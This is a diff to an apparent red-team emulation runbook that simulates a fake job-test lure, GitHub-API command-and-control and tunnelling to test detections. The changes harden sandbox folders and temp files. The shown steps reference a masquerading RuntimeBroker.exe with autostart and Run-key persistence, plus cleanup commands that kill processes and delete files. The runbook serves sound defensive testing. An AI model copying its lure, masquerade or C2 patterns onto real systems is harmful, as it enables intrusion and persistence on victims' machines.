@@ -46,6 +46,7 @@ within the MTTD budget.
 `id: step-01` · identity `developer` · [`T1204.002`](https://attack.mitre.org/techniques/T1204/002/) · platforms `linux` `windows`
 
 ```bash
+rm -rf /tmp/cortexsim-mp025 && mkdir -m 700 /tmp/cortexsim-mp025 || { echo "sandbox /tmp/cortexsim-mp025 could not be created fresh: something else is at that path" >&2; exit 1; }
 STAGE="/tmp/cortexsim-mp025/lure/DubaiAirport_Carrers_IT_Test"
 LURE="$HOME/Downloads/DubaiAirport_Carrers_IT_Test.zip"
 PROJ="$HOME/source/repos/DubaiAirport_Carrers_IT_Test"
@@ -96,7 +97,22 @@ echo "report sha256 FlightManager.csproj f5b12772db6817f7a765a6fe7565fd3d4f87edc
 **windows**
 
 ```bash
-$stage = Join-Path $env:TEMP 'cortexsim-mp025\lure\DubaiAirport_Carrers_IT_Test'
+$sandbox = Join-Path $env:TEMP 'cortexsim-mp025'
+# Windows form of the R2a rule. Whatever is at the path goes (rmdir removes a junction,
+# not its target), then the folder is made WITH its ACL in one call, so no other account
+# can open it in between: SYSTEM, Administrators, this account and a marker ACE no other
+# folder carries. The Get-Acl below refuses anything that was there first; a later step
+# tells this folder from a planted one with the same Get-Acl.
+if (Test-Path -LiteralPath $sandbox) { cmd.exe /c rmdir /s /q "$sandbox" }
+$me = [System.Security.Principal.WindowsIdentity]::GetCurrent().User.Value
+$sd = New-Object System.Security.AccessControl.DirectorySecurity
+$sd.SetSecurityDescriptorSddlForm("D:P(A;OICI;FA;;;SY)(A;OICI;FA;;;BA)(A;OICI;FA;;;$me)(A;;0x1;;;S-1-9-4243-25)", [System.Security.AccessControl.AccessControlSections]::Access)
+$null = [System.IO.Directory]::CreateDirectory($sandbox, $sd)
+$acl = Get-Acl -LiteralPath $sandbox -ErrorAction SilentlyContinue
+$ids = if ($acl) { @($acl.GetAccessRules($true, $true, [System.Security.Principal.SecurityIdentifier]) | ForEach-Object { $_.IdentityReference.Value }) } else { @() }
+if (-not ($acl -and $acl.AreAccessRulesProtected -and (@('S-1-5-18', 'S-1-5-32-544', $me) -contains $acl.GetOwner([System.Security.Principal.SecurityIdentifier]).Value) -and ($ids -contains 'S-1-9-4243-25') -and -not ($ids | Where-Object { $_ -notin 'S-1-5-18', 'S-1-5-32-544', $me, 'S-1-9-4243-25' }))) { Write-Error "sandbox $sandbox could not be created fresh: something else is at that path"; exit 1 }
+if (Get-ChildItem -LiteralPath $sandbox -Force) { Write-Error "sandbox $sandbox is not empty: something else is at that path"; exit 1 }
+$stage = Join-Path $sandbox 'lure\DubaiAirport_Carrers_IT_Test'
 $lure = Join-Path $env:USERPROFILE 'Downloads\DubaiAirport_Carrers_IT_Test.zip'
 $repos = Join-Path $env:USERPROFILE 'source\repos'
 New-Item -ItemType Directory -Force -Path (Join-Path $stage 'FlightManager\Resources'), $repos | Out-Null
@@ -261,12 +277,13 @@ curl -s -m 5 -H 'Accept: application/vnd.github+json' "$C2/search/issues?q=creat
 `id: step-06` · identity `container-runtime` · [`T1102.002`](https://attack.mitre.org/techniques/T1102/002/) · platforms `linux` `container` · descends from `step-05` via `endpoint_network_stitch`
 
 ```bash
+C=$(mktemp -d /tmp/cortexsim.XXXXXX) || exit 1; trap 'rm -rf "$C"' EXIT
 : "${COLLECTOR_URL:=https://collector.cortexsim-canary.invalid/ngfw/eal/events}"
 : "${COLLECTOR_HOST:=collector.cortexsim-canary.invalid}"
 SRC_IP=$(hostname -I | awk '{print $1}')
 SRC_HOST=$(hostname -s)
 SRC_USER=$(id -un developer 2>/dev/null || id -un)
-cat > /tmp/cortexsim-mp025-github.yml <<YML
+cat > "$C/cortexsim-mp025-github.yml" <<YML
 campaign_id: CMP-MP-GITHUB-025
 name: "Blinder Tunnel — GitHub contents-API C2 cadence (SaaS relay at the network boundary)"
 authorized_by: "domain-consultant@paloaltonetworks.com"
@@ -290,7 +307,7 @@ steps:
       src_host: "$SRC_HOST"
       src_user: "$SRC_USER"
 YML
-python3 -m scripts.eal_simulator.cli run /tmp/cortexsim-mp025-github.yml --live
+python3 -m scripts.eal_simulator.cli run "$C/cortexsim-mp025-github.yml" --live
 ```
 
 | Expected detection | Plane | Type | Card |
@@ -339,12 +356,13 @@ dig +short asdfafadafg.online @${LAB_RESOLVER:-127.0.0.53}
 `id: step-09` · identity `container-runtime` · [`T1572`](https://attack.mitre.org/techniques/T1572/) · platforms `linux` `container` · descends from `step-07` via `endpoint_network_stitch`
 
 ```bash
+C=$(mktemp -d /tmp/cortexsim.XXXXXX) || exit 1; trap 'rm -rf "$C"' EXIT
 : "${COLLECTOR_URL:=https://collector.cortexsim-canary.invalid/ngfw/eal/events}"
 : "${COLLECTOR_HOST:=collector.cortexsim-canary.invalid}"
 SRC_IP=$(hostname -I | awk '{print $1}')
 SRC_HOST=$(hostname -s)
 SRC_USER=$(id -un developer 2>/dev/null || id -un)
-cat > /tmp/cortexsim-mp025-tunnel.yml <<YML
+cat > "$C/cortexsim-mp025-tunnel.yml" <<YML
 campaign_id: CMP-MP-TUNNEL-025
 name: "Blinder Tunnel — Blackwood/Chisel tunnel + WildFire verdicts"
 authorized_by: "domain-consultant@paloaltonetworks.com"
@@ -394,7 +412,7 @@ steps:
       src_host: "$SRC_HOST"
       src_user: "$SRC_USER"
 YML
-python3 -m scripts.eal_simulator.cli run /tmp/cortexsim-mp025-tunnel.yml --live
+python3 -m scripts.eal_simulator.cli run "$C/cortexsim-mp025-tunnel.yml" --live
 ```
 
 | Expected detection | Plane | Type | Card |
@@ -420,7 +438,6 @@ python3 -m scripts.eal_simulator.cli run /tmp/cortexsim-mp025-tunnel.yml --live
 ```bash
 for h in /home/* "$HOME"; do rb="$h/.local/share/Microsoft/RuntimeBrokers"; if grep -qs cortexsim-mp025 "$rb/RuntimeBroker.exe.config"; then pkill -f "$rb/RuntimeBroker.exe"; rm -rf "$rb"; fi; a="$h/.config/autostart/MicrosoftRuntime.desktop"; grep -qs cortexsim-mp025 "$a" && rm -f "$a"; p="$h/source/repos/DubaiAirport_Carrers_IT_Test"; if grep -qs 'CortexSim SAFE-MODE replica' "$p/FlightManager/FlightManager.csproj"; then rm -rf "$p" "$h/Downloads/DubaiAirport_Carrers_IT_Test.zip"; fi; done; true
 rm -rf /tmp/cortexsim-mp025
-rm -f /tmp/cortexsim-mp025-github.yml /tmp/cortexsim-mp025-tunnel.yml
 Get-Process -Name RuntimeBroker -ErrorAction SilentlyContinue | Where-Object Path -Like '*\Microsoft\RuntimeBrokers\RuntimeBroker.exe' | Stop-Process -Force -ErrorAction SilentlyContinue
 Get-ItemProperty -Path 'HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run' -Name MicrosoftRuntime -ErrorAction SilentlyContinue | Where-Object MicrosoftRuntime -Like '*\Microsoft\RuntimeBrokers\RuntimeBroker.exe*' | Remove-ItemProperty -Name MicrosoftRuntime -ErrorAction SilentlyContinue
 cmd.exe /c findstr /m /c:cortexsim-mp025 "%LOCALAPPDATA%\Microsoft\RuntimeBrokers\RuntimeBroker.exe.config" && rd /s /q "%LOCALAPPDATA%\Microsoft\RuntimeBrokers"
